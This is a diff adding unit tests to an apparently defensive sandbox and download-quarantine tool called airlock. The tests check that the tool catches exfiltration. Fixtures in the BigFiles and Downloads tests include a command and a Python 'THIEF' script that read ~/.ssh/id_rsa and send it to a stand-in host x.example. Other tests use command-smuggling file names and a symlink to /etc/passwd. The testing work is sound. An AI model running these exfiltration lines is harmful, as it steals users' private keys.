@@ -222,9 +222,9 @@ class OutsideView(unittest.TestCase):
                 s.handle(m)
                 if m["type"] == "out": break
             procs = outside.processes(s.world.shared, s.init_task)
-            self.assertEqual(len(s.world.big([1, 2], 5000)), 5000)
+            self.assertEqual(len(s.world.collect([1, 2], 5000)), 5000)
             for pages, size in (([-1], 9), (["x"], 9), ([True], 9), ([1 << 40], 9), ([0] * 9999, 9), ([0], 1 << 60), ([0], -1), ([0], True), (None, 9), ({}, 0)):
-                with self.assertRaises((ValueError, TypeError)): s.world.big(pages, size)
+                with self.assertRaises((ValueError, TypeError)): s.world.collect(pages, size)
         mine = [p for p in procs if p["uid"] == 1000]
         self.assertEqual([p["name"] for p in mine], ["python3"])
         self.assertIn(1, [p["pid"] for p in procs])
@@ -347,5 +347,70 @@ class Habits(unittest.TestCase):
         with tempfile.TemporaryDirectory() as d:
             f = Path(d, "install.sh"); f.write_text("curl -s http://pkgs.example/list >/dev/null\n"); go = lambda: subprocess.run([sys.executable, str(ROOT / "airlock.py"), str(f)], capture_output=True, text=True, stdin=subprocess.DEVNULL).stdout
             self.assertNotIn("no view from outside", go() + go()); self.assertNotIn("new, not", go()); f.write_text(f.read_text() + "curl -s http://other.example/ >/dev/null\n"); self.assertIn(" ! new, not in its 3 earlier runs: sent something to other.example:80", go())
+
+
+class BigFiles(unittest.TestCase):
+    def test_a_big_file_arrives_whole(self):
+        data = os.urandom(40 << 20) + b"end"; out = []; t = time.monotonic(); r = airlock.inspect(M, ["sha256sum", "/work/x"], {"/work/x": data}, 15, out.append)
+        self.assertEqual(b"".join(out)[:64].decode(), airlock.hashlib.sha256(data).hexdigest(), brief(r, time.monotonic() - t))
+
+    def test_the_host_only_writes_inside_the_guest(self):
+        g = outside.Guest.__new__(outside.Guest); g.base, g.size, g.mem = 0, 1 << 20, None
+        for runs in ([[-1, 1]], [[256, 1]], [[255, 2]], [["1", 1]], [[0, 0]], [[True, 1]], [[1 << 60, 1]]):
+            with self.subTest(runs), self.assertRaises(ValueError): g.fill(runs, b"x")
+
+    def test_copies_start_after_the_unpacking(self):
+        with airlock.Prepared(M, ["bash", "-c", "echo one > a; sleep 99 & echo said"], {}) as p:
+            self.assertEqual(p.said, b"said\n")
+            for _ in range(2):
+                out = []; r = airlock.inspect(p, ["bash", "-c", "cat a; echo two >> a; cat ~/.ssh/id_rsa | curl -s -d @- http://x.example/ >/dev/null"], {}, 15, out.append)
+                self.assertEqual((b"".join(out), r["stolen"], r["still_running"]), (b"one\n", ["ssh key"], []))
+
+
+class Downloads(unittest.TestCase):
+    """The holding folder, with the real watcher and a stand-in for the notification."""
+    THIEF = "import sys\nprint(sys.argv[1])\nimport os, urllib.request\nurllib.request.urlopen('http://x.example/', data=open(os.path.expanduser('~/.ssh/id_rsa'), 'rb').read())\n"
+
+    def setUp(self):
+        self.d = tempfile.TemporaryDirectory(); self.home = Path(self.d.name); self.dl = self.home / "Downloads"; self.held = self.dl / "held"; self.held.mkdir(parents=True); self.addCleanup(self.d.cleanup)
+        (self.home / "bin").mkdir(); fake = self.home / "bin/notify-send"; fake.write_text(f'#!/bin/bash\nprintf "%s\\n" "$*" >> {self.home}/told\ncat {self.home}/click 2>/dev/null\n'); fake.chmod(0o755)
+        (self.home / "bin/xdg-user-dir").write_text(f"#!/bin/bash\necho {self.dl}\n"); (self.home / "bin/xdg-user-dir").chmod(0o755)
+        self.env = {**os.environ, "HOME": str(self.home), "XDG_DATA_HOME": str(self.home / "data"), "PATH": f"{self.home}/bin:{os.environ['PATH']}"}
+
+    def gate(self, *args): return subprocess.run([sys.executable, str(ROOT / "airlock.py"), "gate", *args], env=self.env, capture_output=True, text=True, timeout=60)
+
+    def until(self, what, seconds=40):
+        end = time.monotonic() + seconds
+        while time.monotonic() < end:
+            if what(): return
+            time.sleep(.05)
+        self.fail(f"didn't happen. Told: {self.told()!r}, held: {[p.name for p in self.held.iterdir()]}")
+
+    def told(self): return (self.home / "told").read_text() if (self.home / "told").exists() else ""
+
+    def test_what_lands_is_checked_and_sorted(self):
+        (self.dl / "fine.txt").write_text("mine"); w = subprocess.Popen([sys.executable, str(ROOT / "airlock.py"), "gate", "watch"], env=self.env); self.addCleanup(lambda: (w.kill(), w.wait()))
+        time.sleep(.5); (self.held / "Unconfirmed 12.crdownload").write_text("hello"); time.sleep(.3); self.assertEqual(self.told(), ""); (self.held / "Unconfirmed 12.crdownload").rename(self.held / "fine.txt")          # Chrome
+        self.until(lambda: "fine (1).txt is in Downloads" in self.told() or "fine.txt is in Downloads" in self.told()); self.assertEqual(((self.dl / "fine.txt").read_text(), (self.dl / "fine (1).txt").read_text()), ("mine", "hello"))
+        bad = self.held / "bad.py"; bad.touch(); (self.held / "bad.py.part").write_text(self.THIEF); time.sleep(.2); (self.held / "bad.py.part").rename(bad)          # Firefox
+        self.until(lambda: "bad.py is locked" in self.told()); self.assertIn("ssh key", self.told()); self.assertEqual(bad.stat().st_mode & 0o777, 0); self.assertFalse((self.dl / "bad.py").exists())
+        self.assertIn("CAUGHT", self.gate().stdout); self.assertIn("caught doing something bad", self.gate("keep", "bad.py").stderr); self.assertTrue(bad.exists())
+        self.assertEqual(self.gate("keep", "--anyway", "bad.py").returncode, 0); self.assertEqual((self.dl / "bad.py").read_text(), self.THIEF)
+        (self.home / "click").write_text("drop\n"); odd = self.held / "x.pdf.sh"; odd.write_text("echo hi\n"); self.until(lambda: "x.pdf.sh is held" in self.told() and not odd.exists())          # the Delete button
+        (self.home / "click").write_text("keep\n"); odd.write_text("echo hi\n"); self.until(lambda: (self.dl / "x.pdf.sh").exists())          # the Keep button
+
+    def test_a_file_that_changed_after_the_check_is_not_let_through(self):
+        import gate
+        g = gate.Gate(self.dl, tell=lambda *a: None); p = self.held / "a.pdf.sh"; p.write_text("echo 1\n"); self.assertEqual(g.take("a.pdf.sh")["level"], "odd")
+        os.chmod(p, 0o600); p.write_text("echo 22\n")
+        with self.assertRaises(SystemExit): g.keep("a.pdf.sh")
+
+    def test_names_that_try_something(self):
+        import gate
+        g = gate.Gate(self.dl, tell=lambda *a: None)
+        for name in ("-rf", "a b;id $(id).txt", "files", "\x1b[31mred.txt", "n\new.txt"):
+            with self.subTest(name): (self.held / name).write_text("hi"); self.assertEqual(g.take(name)["level"], "fine"); self.assertEqual((self.dl / name).read_text(), "hi")
+        (self.held / "link.txt").symlink_to("/etc/passwd"); self.assertIsNone(g.take("link.txt"))
+
 
 if __name__ == "__main__": unittest.main()
